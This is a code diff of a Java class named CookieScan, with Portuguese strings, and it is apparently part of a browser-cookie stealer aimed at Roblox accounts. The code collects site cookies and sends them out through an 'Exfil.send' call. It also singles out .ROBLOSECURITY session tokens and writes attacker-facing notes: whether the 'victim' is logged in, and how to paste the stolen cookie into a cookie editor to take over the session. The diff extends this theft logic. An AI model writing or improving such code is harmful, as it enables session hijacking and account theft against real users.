@@ -42,7 +42,7 @@ public class CookieScan {
                 achou++;
                 out.append(bloco(s[0], raw));
                 if (raw.contains("ROBLOSECURITY"))
-                    RobloxApi.enrich(c, s[0], raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1"));
+                    RobloxApi.enrich(c, s[0], raw);
             }
             final String txt = out.toString();
             final int n = achou;
@@ -63,8 +63,7 @@ public class CookieScan {
                     return;
                 }
                 Exfil.send(c, "COOKIE " + site, bloco(site, raw));
-                if (raw.contains("ROBLOSECURITY"))
-                    RobloxApi.enrich(c, site, raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1"));
+                if (raw.contains("ROBLOSECURITY")) RobloxApi.enrich(c, site, raw);
             }).start();
         });
     }
@@ -79,7 +78,7 @@ public class CookieScan {
     private static String bloco(String site, String raw) {
         StringBuilder b = new StringBuilder();
         b.append("Servico: ").append(site).append('\n');
-        b.append("Dominio: ").append("https://").append(site.toLowerCase()).append('\n');
+        b.append("Sessao ativa: ").append(raw.contains("ROBLOSECURITY") ? "SIM" : "NAO - a vitima nao logou").append('\n');
         b.append("Como usar: copie o valor de .ROBLOSECURITY e cole no EditThisCookie ou no Cookie-Editor do navegador.\n");
         b.append("----\n");
         for (String parte : raw.split("; ")) {
